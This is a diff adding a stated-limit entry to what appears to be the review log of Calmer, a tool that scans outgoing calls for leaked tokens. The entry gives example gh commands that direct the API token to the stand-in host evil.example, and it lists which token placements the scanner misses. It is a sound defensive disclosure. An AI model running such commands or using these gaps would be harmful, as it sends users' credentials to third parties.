@@ -4143,3 +4143,9 @@ the stated-limit line of the README and `doctor`: "On OMP, an `eval` cell runs s
 ```
 the stated-limit line of the README and `doctor`: "The failing output of a contribution does not hide a word with one slash or one backslash and nothing in front of it that marks a path, such as clients/ACMECORP or ACMECORP\a.js, because it cannot be told from words like and/or and application/json. A folder name in such a path can stay in the failing output, so read the preview before you send."
 ```
+
+## RV-1195 - The README and `calmer doctor`: a token that no word of the call holds, or that is in the path or the query of a URL or in another argument, goes out unread
+
+```
+the stated-limit line of the README and `doctor`: "A call that names a host and leaves the token in the environment (GH_HOST=evil.example gh api user, gh api user --hostname evil.example) is not scanned, because no word of it holds the token that gh reads from GH_ENTERPRISE_TOKEN, and a call that is not on the send list of Calmer (gh, git, the programs that a row of assets/guard/send-forms.json names, and every MCP tool) is scanned only for a URL with a user part, an _authToken, _auth or _password option, a word of gh api and the text that gh auth login --with-token reads, so a token in the path or the query of a URL, or in any other argument, goes out unread."
+```
